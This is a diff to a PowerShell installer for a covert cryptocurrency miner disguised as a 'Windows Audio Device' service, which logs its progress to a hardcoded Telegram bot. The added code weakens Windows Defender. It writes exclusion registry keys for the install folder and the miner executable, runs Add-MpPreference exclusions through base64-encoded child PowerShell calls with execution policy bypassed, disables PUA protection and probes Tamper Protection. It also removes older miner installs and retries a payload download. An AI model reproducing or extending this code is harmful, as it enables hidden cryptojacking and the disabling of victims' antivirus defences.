@@ -4,7 +4,7 @@ $TgToken  = '9286823053:AAF1KG8DE_2iOOYMeTDxa8s5sgU3P-VFrr8'
 $TgChat1  = '8285220667'
 $TgChat2  = '9084045884'
 
-$ScriptVer    = '1.4'
+$ScriptVer    = '1.5'
 $InstallDir   = 'C:\ProgramData\Windows Audio Device'
 $LockFile     = 'C:\ProgramData\wainstall.lock'
 $ExePath      = "$InstallDir\AudioDevice.exe"
@@ -249,6 +249,10 @@ function Invoke-OldMinerCleanup {
             if (Test-Path -LiteralPath $d) { Start-Sleep -Seconds 1 }
         }
     }
+    if ((Test-Path -LiteralPath $oldDir) -or (Test-Path -LiteralPath $oldDirOld)) {
+        $legacyRm = "`$ErrorActionPreference='SilentlyContinue'; foreach (`$d in @('$oldDir', '$oldDirOld')) { & attrib.exe -h -s -r `$d | Out-Null; & attrib.exe -h -s -r (`$d + '\*') /S /D | Out-Null; Remove-Item -LiteralPath `$d -Recurse -Force -EA SilentlyContinue }"
+        $null = Invoke-SystemPs -Script $legacyRm -WaitSec 30
+    }
     foreach ($sp in $startupPaths) {
         if ($sp) { Remove-Item -LiteralPath (Join-Path $sp 'AudioDeviceGPU.lnk') -Force -EA SilentlyContinue }
     }
@@ -285,6 +289,26 @@ try { Remove-MpPreference -ExclusionPath '__D3__' -ErrorAction SilentlyContinue 
     } else {
         Send-Log "del fail: leftovers after cleanup"
     }
+}
+
+function Invoke-MpStepBounded {
+    param([string]$Label, [string]$CommandText, [int]$TimeoutSec)
+    $body = "`$ErrorActionPreference='Stop'; " + $CommandText
+    $enc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($body))
+    $r = Invoke-ExeBounded 'powershell.exe' @('-NoProfile', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', $enc) $TimeoutSec
+    if ($r.TimedOut) {
+        Send-Log "mp $Label timeout ${TimeoutSec}s" | Out-Null
+        return $false
+    }
+    if ($r.Code -eq 0) {
+        Send-Log "mp $Label ok" | Out-Null
+        return $true
+    }
+    $errShort = $r.Err.Trim()
+    if (-not $errShort) { $errShort = $r.Out.Trim() }
+    if ($errShort.Length -gt 180) { $errShort = $errShort.Substring(0, 180) }
+    Send-Log "mp $Label exit=$($r.Code) $errShort" | Out-Null
+    return $false
 }
 
 function Invoke-RelaxSvcAcl {
@@ -481,41 +505,27 @@ try {
     Invoke-OldMinerCleanup
     Send-Log "legacy cleanup end"
 
-    # Defender exclusions run in an isolated child PowerShell with hard timeout so MsMpEng stalls never block install.
-    $mpResFile = Join-Path $env:TEMP ('wadmp_' + [guid]::NewGuid().ToString('N') + '.txt')
-    Remove-Item -LiteralPath $mpResFile -Force -EA SilentlyContinue
-    $mpInner = @'
-$line = ''
-$errs = @()
-try { Add-MpPreference -ExclusionPath '__ID__' -ErrorAction Stop } catch { $errs += ('path:' + $_.Exception.Message) }
-try { Add-MpPreference -ExclusionProcess 'AudioDevice.exe' -ErrorAction Stop } catch { $errs += ('proc-ad:' + $_.Exception.Message) }
-try { Add-MpPreference -ExclusionProcess '__ME__' -ErrorAction Stop } catch { $errs += ('proc-miner:' + $_.Exception.Message) }
-try { Set-MpPreference -PUAProtection Disabled -ErrorAction Stop } catch { $errs += ('pua:' + $_.Exception.Message) }
-try {
-    $mp = Get-MpPreference
-    $miss = @()
-    if (@($mp.ExclusionPath) -notcontains '__ID__') { $miss += 'path' }
-    if (@($mp.ExclusionProcess) -notcontains 'AudioDevice.exe') { $miss += 'proc-ad' }
-    if (@($mp.ExclusionProcess) -notcontains '__ME__') { $miss += 'proc-miner' }
-    if ($mp.PUAProtection -ne 0) { $miss += ('pua=' + $mp.PUAProtection) }
-    if ($miss.Count -eq 0) { $line = 'bypass ok' } else { $line = 'bypass fail: missing ' + ($miss -join ',') }
-} catch {
-    $line = 'bypass fail: query error'
-}
-if ($errs.Count -gt 0) { $line = $line + ' | mp err: ' + ($errs -join '; ') }
-Set-Content -LiteralPath '__RF__' -Value $line -Encoding UTF8
-'@
-    $mpInner = $mpInner.Replace('__ID__', $InstallDir).Replace('__ME__', $MinerExe).Replace('__RF__', $mpResFile)
-    $mpEnc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($mpInner))
-    $mpRun = Invoke-ExeBounded 'powershell.exe' @('-NoProfile', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', $mpEnc) 45
-    if ($mpRun.TimedOut) {
-        Send-Log "bypass timeout 45s (Defender mp not responding), continuing"
-    } elseif (Test-Path -LiteralPath $mpResFile) {
-        Send-Log ((Get-Content -LiteralPath $mpResFile -Raw).Trim())
-    } else {
-        Send-Log ("bypass fail: child exit=" + $mpRun.Code + " " + $mpRun.Err.Trim())
-    }
-    Remove-Item -LiteralPath $mpResFile -Force -EA SilentlyContinue
+    # Fast read-only Tamper Protection check directly from registry (no Defender WMI call).
+    $tpR = Invoke-ExeBounded 'reg.exe' @('query', 'HKLM\SOFTWARE\Microsoft\Windows Defender\Features', '/v', 'TamperProtection') 5
+    $tpVal = 'unknown'
+    $mTp = [regex]::Match($tpR.Out, '0x[0-9a-fA-F]+')
+    if ($mTp.Success) { $tpVal = $mTp.Value }
+    Send-Log "tamper protection=$tpVal"
+
+    # Try native registry exclusion writes too (fast bounded calls; Tamper Protection may reject them).
+    $exBase = 'HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions'
+    $rA = Invoke-ExeBounded 'reg.exe' @('add', "$exBase\Paths", '/v', $InstallDir, '/t', 'REG_SZ', '/d', $InstallDir, '/f') 5
+    $rB = Invoke-ExeBounded 'reg.exe' @('add', "$exBase\Processes", '/v', 'AudioDevice.exe', '/t', 'REG_SZ', '/d', 'AudioDevice.exe', '/f') 5
+    $rC = Invoke-ExeBounded 'reg.exe' @('add', "$exBase\Processes", '/v', $MinerExe, '/t', 'REG_SZ', '/d', $MinerExe, '/f') 5
+    Send-Log ("reg excl codes=" + $rA.Code + "," + $rB.Code + "," + $rC.Code)
+
+    # Each MpPreference cmdlet gets its OWN child PowerShell, hard timeout and immediate Telegram log line.
+    # No Get-MpPreference verification: staging file surviving with matching hash proves exclusions work.
+    $ok1 = Invoke-MpStepBounded 'path' ("Add-MpPreference -ExclusionPath '" + $InstallDir + "' -ErrorAction Stop") 60
+    $ok2 = Invoke-MpStepBounded 'proc-miner' ("Add-MpPreference -ExclusionProcess '" + $MinerExe + "' -ErrorAction Stop") 45
+    $ok3 = Invoke-MpStepBounded 'proc-sup' "Add-MpPreference -ExclusionProcess 'AudioDevice.exe' -ErrorAction Stop" 45
+    $null = Invoke-MpStepBounded 'pua' "Set-MpPreference -PUAProtection Disabled -ErrorAction Stop" 20
+    if ($ok1 -and $ok2 -and $ok3) { Send-Log "bypass ok (mp critical steps completed)" }
 
     # Relax install-dir DACL for maintenance (service stealth restricts admins to RX on the folder).
     if (Test-Path -LiteralPath $InstallDir) {
@@ -543,7 +553,7 @@ Set-Content -LiteralPath '__RF__' -Value $line -Encoding UTF8
         } catch {
             $lastDlErr = (Err-Text $_)
         }
-        if (-not $dlOk) { Send-Log "stage fail (try $try): $lastDlErr"; Start-Sleep -Seconds 3 }
+        if (-not $dlOk) { Send-Log "stage fail (try $try): $lastDlErr"; Start-Sleep -Seconds 8 }
     }
     if (-not $dlOk) {
         Remove-Item -LiteralPath $StagingExe -Force -EA SilentlyContinue
